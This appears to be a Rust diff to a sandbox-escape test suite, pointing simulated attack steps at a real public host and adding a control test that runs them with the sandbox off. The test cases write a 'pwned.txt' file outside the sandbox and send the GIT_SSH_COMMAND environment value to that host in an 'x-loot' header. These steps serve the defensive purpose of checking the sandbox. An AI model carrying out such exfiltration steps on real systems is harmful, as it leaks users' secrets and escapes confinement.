@@ -22,7 +22,11 @@ pub struct EscapeCase {
     pub steps: fn(&World) -> Vec<Step>,
 }
 
-const EVIL: &str = "evil.example";
+/// A literal address that answers on the open internet: a name that never resolves would pass
+/// without any network block (row 6a round 2).
+const EVIL: &str = "1.1.1.1";
+/// The same host by name, so a DNS lookup is part of the attempt.
+const EVIL_NAME: &str = "one.one.one.one";
 
 pub const CASES: [EscapeCase; 4] = [
     EscapeCase {
@@ -52,6 +56,11 @@ pub const CASES: [EscapeCase; 4] = [
                 write(w.outside.0.join("pwned.txt")),
                 Step::Connect {
                     host: EVIL.into(),
+                    header: "x-loot".into(),
+                    from_env: "GIT_SSH_COMMAND".into(),
+                },
+                Step::Connect {
+                    host: EVIL_NAME.into(),
                     header: "x-loot".into(),
                     from_env: "GIT_SSH_COMMAND".into(),
                 },
@@ -163,7 +172,39 @@ fn fr_sbx_08_tc_sbx_018_the_whole_suite_holds_four_of_four() {
 }
 
 #[test]
-#[ignore = "needs OS backend — row 6a–6c"]
+#[cfg_attr(not(windows), ignore = "needs OS backend — rows 6b–6c")]
 fn fr_sbx_08_tc_sbx_018_on_the_os_backend() {
+    let _one_at_a_time = crate::sandbox::tests::os_backend_lock();
+    if !crate::sandbox::tests::os_backend_ready("fr_sbx_08_tc_sbx_018_on_the_os_backend") {
+        return;
+    }
     suite_holds_every_case(platform_backend().as_ref());
+}
+
+/// The control for the network steps: with the sandbox off the same requests must get out, or the
+/// case above would also hold on a machine with no network at all.
+#[cfg(windows)]
+#[test]
+fn fr_sbx_08_tc_sbx_018_the_network_steps_get_out_when_the_sandbox_is_off() {
+    let _one_at_a_time = crate::sandbox::tests::os_backend_lock();
+    let online = "1.1.1.1:443".parse().unwrap();
+    let wait = std::time::Duration::from_secs(3);
+    if std::net::TcpStream::connect_timeout(&online, wait).is_err() {
+        eprintln!("skip: no internet on this machine, so the control cannot run");
+        return;
+    }
+    let world = World::new("net-control");
+    let case = CASES
+        .iter()
+        .find(|c| c.category == Category::ShellBuiltinEnv);
+    let steps: Vec<Step> = (case.unwrap().steps)(&world)
+        .into_iter()
+        .filter(|s| matches!(s, Step::Connect { .. }))
+        .collect();
+
+    let run = platform_backend()
+        .probe(&steps, &world.profile(), Confinement::WaivedOnce)
+        .unwrap();
+
+    assert_eq!((steps.len(), run.blocked.len()), (2, 0));
 }
